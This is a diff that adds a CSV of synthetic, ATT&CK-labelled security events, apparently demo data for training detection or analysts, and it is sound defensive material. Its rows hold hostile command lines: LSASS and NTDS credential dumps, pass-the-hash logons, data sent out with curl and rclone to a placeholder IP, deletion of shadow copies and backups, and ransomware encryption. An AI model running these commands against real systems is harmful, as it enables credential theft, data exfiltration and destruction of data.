@@ -1,0 +1,51 @@
+event_id,timestamp,sequence_id,asset_id,event_type,source,user,process,command,source_ip,destination_ip,technique,tactic
+EVT-D00001,2026-03-02 09:00:00,DEMO-S01,WS-01,authentication,WindowsSecurity,CORP\jdoe,lsass.exe,4624 logon type 2 interactive for jdoe,10.10.20.11,,,Benign
+EVT-D00002,2026-03-02 09:08:07,DEMO-S01,WS-01,process_creation,EDR,CORP\jdoe,winword.exe,winword.exe /n C:\Users\jdoe\Downloads\Invoice_25.docm (child process: cmd.exe),10.10.20.11,,T1204.002,Execution
+EVT-D00003,2026-03-02 09:08:16,DEMO-S01,WS-01,process_creation,Sysmon,CORP\jdoe,powershell.exe,powershell.exe -nop -w hidden -enc <encoded_command>,10.10.20.11,,T1059.001,Execution
+EVT-D00004,2026-03-03 09:00:00,DEMO-S02,WS-01,authentication,WindowsSecurity,CORP\asmith,lsass.exe,4624 logon type 2 interactive for asmith,10.10.20.11,,,Benign
+EVT-D00005,2026-03-03 09:02:15,DEMO-S02,WS-01,process_creation,EDR,CORP\asmith,winword.exe,winword.exe /n C:\Users\asmith\Downloads\Invoice_37.docm (child process: cmd.exe),10.10.20.11,,T1204.002,Execution
+EVT-D00006,2026-03-03 09:03:25,DEMO-S02,WS-01,process_creation,Sysmon,CORP\asmith,powershell.exe,powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Users\Public\data_bk.ps1,10.10.20.11,,T1059.001,Execution
+EVT-D00007,2026-03-03 09:23:04,DEMO-S02,WS-01,process_creation,Sysmon,CORP\asmith,systeminfo.exe,systeminfo.exe,10.10.20.11,,T1082,Discovery
+EVT-D00008,2026-03-03 09:25:39,DEMO-S02,WS-01,process_access,Sysmon,CORP\asmith,rundll32.exe,"rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump <lsass_pid> C:\Windows\Temp\data_bk.dmp full",10.10.20.11,,T1003.001,Credential Access
+EVT-D00009,2026-03-04 09:00:00,DEMO-S03,DC-01,process_creation,Sysmon,CORP\adm.ops,powershell.exe,powershell.exe -nop -w hidden -enc <encoded_command>,10.10.10.2,,T1059.001,Execution
+EVT-D00010,2026-03-04 09:31:17,DEMO-S03,DC-01,process_creation,Sysmon,CORP\adm.ops,net.exe,"net.exe group ""Domain Admins"" /domain",10.10.10.2,,T1087.002,Discovery
+EVT-D00011,2026-03-04 09:39:23,DEMO-S03,DC-01,process_creation,Sysmon,CORP\adm.ops,svchost.exe,svchost.exe -k netsvcs -p -s wuauserv,10.10.10.2,,,Benign
+EVT-D00012,2026-03-04 09:46:33,DEMO-S03,DC-01,authentication,WindowsSecurity,CORP\adm.ops,lsass.exe,4769 TGS request with RC4 encryption (0x17) for service MSSQLSvc/dc-01.corp.local,10.10.10.2,10.10.10.30,T1558.003,Credential Access
+EVT-D00013,2026-03-04 09:47:34,DEMO-S03,DC-01,process_creation,Sysmon,CORP\adm.ops,ntdsutil.exe,"ntdsutil.exe ""ac i ntds"" ifm ""create full C:\Windows\Temp\report_q3""",10.10.10.2,,T1003.003,Credential Access
+EVT-D00014,2026-03-05 09:00:00,DEMO-S04,DEV-01,dns_query,Sysmon,CORP\devops1,chrome.exe,DNS query update.microsoft.com,10.10.30.21,,,Benign
+EVT-D00015,2026-03-05 09:08:00,DEMO-S04,DEV-01,process_creation,Sysmon,CORP\devops1,cmd.exe,cmd.exe /c C:\Users\devops1\AppData\Local\Temp\taskhost32.bat,10.10.30.21,,T1059.003,Execution
+EVT-D00016,2026-03-05 09:14:48,DEMO-S04,DEV-01,process_creation,Sysmon,CORP\devops1,whoami.exe,whoami.exe /all,10.10.30.21,,T1082,Discovery
+EVT-D00017,2026-03-05 09:16:10,DEMO-S04,DEV-01,process_creation,Sysmon,CORP\devops1,net.exe,net.exe user /domain,10.10.30.21,,T1087.002,Discovery
+EVT-D00018,2026-03-05 09:17:20,DEMO-S04,DEV-01,network_connection,Sysmon,CORP\devops1,nmap.exe,"nmap.exe -sS -p 22,135,445,3389,5985 10.10.0.0/16",10.10.30.21,10.10.10.15,T1046,Discovery
+EVT-D00019,2026-03-06 09:00:00,DEMO-S05,FS-01,process_creation,EDR,CORP\mkhan,explorer.exe,explorer.exe C:\Users\mkhan\Downloads\msedgeupd.lnk (child process: powershell.exe),10.10.10.15,,T1204.002,Execution
+EVT-D00020,2026-03-06 09:01:22,DEMO-S05,FS-01,process_creation,Sysmon,CORP\mkhan,powershell.exe,powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Users\Public\msedgeupd.ps1,10.10.10.15,,T1059.001,Execution
+EVT-D00021,2026-03-06 09:40:16,DEMO-S05,FS-01,process_access,Sysmon,CORP\mkhan,procdump.exe,procdump.exe -ma lsass.exe C:\Windows\Temp\msedgeupd.dmp,10.10.10.15,,T1003.001,Credential Access
+EVT-D00022,2026-03-06 09:43:57,DEMO-S05,FS-01,remote_logon,WindowsSecurity,CORP\mkhan,lsass.exe,4624 logon type 3 NTLM for mkhan from 10.10.20.45 with no prior interactive logon,10.10.20.45,10.10.10.15,T1550.002,Lateral Movement
+EVT-D00023,2026-03-06 09:44:19,DEMO-S05,FS-01,network_connection,Sysmon,CORP\mkhan,System,SMB session setup to \\fs-01.corp.local\ADMIN$ from 10.10.20.45,10.10.20.45,10.10.10.15,T1021.002,Lateral Movement
+EVT-D00024,2026-03-07 09:00:00,DEMO-S06,DC-01,process_creation,Sysmon,CORP\adm.ops,powershell.exe,powershell.exe -nop -w hidden -enc <encoded_command>,10.10.10.2,,T1059.001,Execution
+EVT-D00025,2026-03-07 09:01:36,DEMO-S06,DC-01,process_creation,Sysmon,CORP\adm.ops,nltest.exe,nltest.exe /dclist:corp.local,10.10.10.2,,T1018,Discovery
+EVT-D00026,2026-03-07 09:17:19,DEMO-S06,DC-01,process_access,Sysmon,CORP\adm.ops,rundll32.exe,"rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump <lsass_pid> C:\Windows\Temp\report_q3.dmp full",10.10.10.2,,T1003.001,Credential Access
+EVT-D00027,2026-03-07 09:18:29,DEMO-S06,DC-01,process_creation,Sysmon,CORP\adm.ops,cmd.exe,cmd.exe /c ipconfig,10.10.10.2,,,Benign
+EVT-D00028,2026-03-07 09:21:09,DEMO-S06,DC-01,remote_logon,WindowsSecurity,CORP\adm.ops,svchost.exe,4624 logon type 10 (RemoteInteractive) for adm.ops from 10.10.20.45,10.10.20.45,10.10.10.2,T1021.001,Lateral Movement
+EVT-D00029,2026-03-08 09:00:00,DEMO-S07,DB-01,authentication,WindowsSecurity,CORP\svc_sql,lsass.exe,4624 logon type 2 interactive for svc_sql,10.10.10.25,,,Benign
+EVT-D00030,2026-03-08 09:03:29,DEMO-S07,DB-01,process_creation,Sysmon,CORP\svc_sql,powershell.exe,powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Users\Public\syscache.ps1,10.10.10.25,,T1059.001,Execution
+EVT-D00031,2026-03-08 09:32:35,DEMO-S07,DB-01,remote_logon,WindowsSecurity,CORP\svc_sql,lsass.exe,4624 logon type 9 (NewCredentials) NTLM by svc_sql from 10.10.20.45,10.10.20.45,10.10.10.25,T1550.002,Lateral Movement
+EVT-D00032,2026-03-08 09:46:08,DEMO-S07,DB-01,database_query,DBAudit,CORP\svc_sql,sqlcmd.exe,SELECT * FROM customers (rows returned: 250000) by svc_sql,10.10.10.25,,T1213,Collection
+EVT-D00033,2026-03-08 09:46:51,DEMO-S07,DB-01,process_creation,Sysmon,CORP\svc_sql,7z.exe,7z.exe a -p<password> C:\Windows\Temp\syscache.7z C:\Data\*,10.10.10.25,,T1560.001,Collection
+EVT-D00034,2026-03-09 09:00:00,DEMO-S08,DB-01,process_creation,Sysmon,CORP\adm.dba,powershell.exe,powershell.exe -nop -w hidden -enc <encoded_command>,10.10.10.25,,T1059.001,Execution
+EVT-D00035,2026-03-09 09:27:37,DEMO-S08,DB-01,database_query,DBAudit,CORP\adm.dba,sqlservr.exe,bulk export of table dbo.accounts via bcp.exe (rows: 1200000),10.10.10.25,,T1213,Collection
+EVT-D00036,2026-03-09 09:28:23,DEMO-S08,DB-01,process_creation,Sysmon,CORP\adm.dba,7z.exe,7z.exe a -p<password> C:\Windows\Temp\winlog.7z C:\Data\*,10.10.10.25,,T1560.001,Collection
+EVT-D00037,2026-03-09 10:06:32,DEMO-S08,DB-01,data_transfer,Proxy,CORP\adm.dba,rclone.exe,rclone.exe copy C:\Windows\Temp\stage remote:backup --transfers 8,10.10.10.25,203.0.113.45,T1567.002,Exfiltration
+EVT-D00038,2026-03-09 10:07:12,DEMO-S08,DB-01,network_connection,Firewall,CORP\adm.dba,curl.exe,curl.exe -T C:\Windows\Temp\winlog.7z ftp://203.0.113.45/upload/,10.10.10.25,203.0.113.45,T1048.003,Exfiltration
+EVT-D00039,2026-03-10 09:00:00,DEMO-S09,WEB-01,process_creation,Sysmon,CORP\adm.ops,cmd.exe,cmd.exe /c start /b C:\ProgramData\syscache.exe,10.10.10.5,,T1059.003,Execution
+EVT-D00040,2026-03-10 09:10:36,DEMO-S09,WEB-01,process_access,Sysmon,CORP\adm.ops,procdump.exe,procdump.exe -ma lsass.exe C:\Windows\Temp\syscache.dmp,10.10.10.5,,T1003.001,Credential Access
+EVT-D00041,2026-03-10 09:22:42,DEMO-S09,WEB-01,network_connection,WindowsSecurity,CORP\adm.ops,System,5145 admin share access \\web-01.corp.local\C$ by adm.ops from 10.10.20.45,10.10.20.45,10.10.10.5,T1021.002,Lateral Movement
+EVT-D00042,2026-03-10 09:44:29,DEMO-S09,WEB-01,process_creation,Sysmon,CORP\adm.ops,vssadmin.exe,vssadmin.exe delete shadows /all /quiet,10.10.10.5,,T1490,Impact
+EVT-D00043,2026-03-10 09:45:52,DEMO-S09,WEB-01,file_modification,EDR,CORP\adm.ops,unknown.exe,mass file rename: 3412 files renamed to *.locked in 60s by syscache.exe,10.10.10.5,,T1486,Impact
+EVT-D00044,2026-03-11 09:00:00,DEMO-S10,CDB-01,process_creation,Sysmon,CORP\adm.dba,powershell.exe,powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Users\Public\syscache.ps1,10.10.10.30,,T1059.001,Execution
+EVT-D00045,2026-03-11 09:04:51,DEMO-S10,CDB-01,process_creation,Sysmon,CORP\adm.dba,net.exe,"net.exe group ""Domain Admins"" /domain",10.10.10.30,,T1087.002,Discovery
+EVT-D00046,2026-03-11 09:21:12,DEMO-S10,CDB-01,database_query,DBAudit,CORP\adm.dba,sqlcmd.exe,SELECT * FROM customers (rows returned: 250000) by adm.dba,10.10.10.30,,T1213,Collection
+EVT-D00047,2026-03-11 09:24:44,DEMO-S10,CDB-01,scheduled_task,WindowsSecurity,CORP\adm.dba,BackupAgent.exe,BackupAgent.exe nightly job started,10.10.10.30,,,Benign
+EVT-D00048,2026-03-11 09:27:20,DEMO-S10,CDB-01,service_stop,WindowsSecurity,CORP\adm.dba,net.exe,"net.exe stop ""SQLSERVERAGENT"" /y",10.10.10.30,,T1489,Impact
+EVT-D00049,2026-03-11 09:27:26,DEMO-S10,CDB-01,process_creation,Sysmon,CORP\adm.dba,wbadmin.exe,wbadmin.exe delete catalog -quiet,10.10.10.30,,T1490,Impact
+EVT-D00050,2026-03-11 09:28:27,DEMO-S10,CDB-01,file_modification,EDR,CORP\adm.dba,unknown.exe,"high-entropy writes to 5120 files under C:\Data by syscache.exe, ransom note README_RESTORE.txt created",10.10.10.30,,T1486,Impact
